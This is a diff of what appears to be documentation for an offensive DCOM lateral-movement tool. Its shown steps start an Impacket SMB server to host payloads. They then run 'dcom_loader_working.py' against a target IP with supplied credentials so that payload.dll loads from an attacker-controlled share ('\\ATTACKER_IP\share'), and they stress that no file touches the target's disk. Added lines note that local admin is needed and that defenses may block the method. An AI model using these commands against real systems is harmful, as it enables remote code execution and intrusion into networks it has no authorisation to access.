@@ -200,10 +200,10 @@ mcs /target:library /out:payload.dll payload_installutil.cs
 
 ```bash
 # Using Impacket
-sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py share /path/to/payloads -smb2support
+sudo smbserver.py share /path/to/payloads -smb2support
 
 # Or using smbserver with authentication
-sudo python3 smbserver.py share /path/to/payloads -username guest -password guest -smb2support
+sudo smbserver.py share /path/to/payloads -username guest -password guest -smb2support
 ```
 
 **Step 2: Execute via DCOM**
@@ -215,7 +215,7 @@ python3 dcom_loader_working.py 192.168.1.10 \
     -p 'P@ssw0rd' \
     -a payload.dll \
     -m installutil \
-    -s '\\ATTACKER_IP\share\payload.dll'
+    -s '\\ATTACKER_IP\share\'
 ```
 
 **What happens:**
@@ -227,6 +227,7 @@ python3 dcom_loader_working.py 192.168.1.10 \
 4. Payload creates hardlink
 5. No file written to target disk
 ```
+***Note: Group Policy may disable unauthenticated smb request to remote server. In addition, windows may block .NET assembly loaded from remote server. Then this method is not reliable***
 
 ---
 
@@ -236,7 +237,7 @@ python3 dcom_loader_working.py 192.168.1.10 \
 
 **Prerequisites:**
 - Compiled payload.dll
-- SMB access to target C$ share
+- SMB access to target C$ share (need local admin)
 
 ```bash
 python3 dcom_loader_working.py 192.168.1.10 \
